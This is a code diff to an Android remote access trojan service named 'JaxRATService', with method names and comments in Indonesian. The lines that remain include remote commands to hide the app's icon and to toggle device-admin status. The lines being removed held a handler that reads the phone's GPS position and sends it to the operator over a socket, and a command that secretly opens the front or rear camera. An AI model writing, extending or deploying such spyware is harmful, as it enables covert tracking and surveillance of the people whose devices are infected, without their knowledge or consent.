@@ -1,6 +1,5 @@
 package com.ezax.agent;
 
-import android.Manifest;
 import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
@@ -13,8 +12,6 @@ import android.content.pm.PackageManager;
 import android.hardware.camera2.CameraAccessException;
 import android.hardware.camera2.CameraCharacteristics;
 import android.hardware.camera2.CameraManager;
-import android.location.Location;
-import android.location.LocationManager;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
@@ -22,10 +19,8 @@ import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.util.Log;
+import android.widget.Toast;
 import androidx.core.app.NotificationCompat;
-import androidx.core.content.ContextCompat;
-
-import org.json.JSONObject;
 
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
@@ -79,42 +74,6 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("admin_off")) { matikanAdmin(); }
         else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
-        
-        // LOGIKA GPS AKURAT
-        else if (cleanCmd.equals("get_gps_accurate")) {
-            ambilGpsAkurat();
-        }
-        
-        // LOGIKA LIVE CAMERA
-        else if (cleanCmd.startsWith("livecam|")) {
-            String posisi = cleanCmd.split("\\|")[1];
-            Intent camIntent = new Intent(this, CameraActivity.class);
-            camIntent.putExtra("FRONT", posisi.equals("depan"));
-            camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
-            startActivity(camIntent);
-        }
-    }
-
-    private void ambilGpsAkurat() {
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
-            Log.e("JXR_GPS", "Izin lokasi ditolak");
-            return;
-        }
-        LocationManager lm = (LocationManager) getSystemService(Context.LOCATION_SERVICE);
-        Location loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-        if (loc == null) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
-        
-        if (loc != null) {
-            try {
-                JSONObject gpsData = new JSONObject();
-                gpsData.put("lat", loc.getLatitude());
-                gpsData.put("lng", loc.getLongitude());
-                SocketManager.emitGps(gpsData);
-                Log.d("JXR_GPS", "GPS Terkirim: " + loc.getLatitude() + ", " + loc.getLongitude());
-            } catch (Exception e) {}
-        } else {
-            Log.e("JXR_GPS", "Lokasi tidak ditemukan");
-        }
     }
 
     private void aktifkanAdmin() {
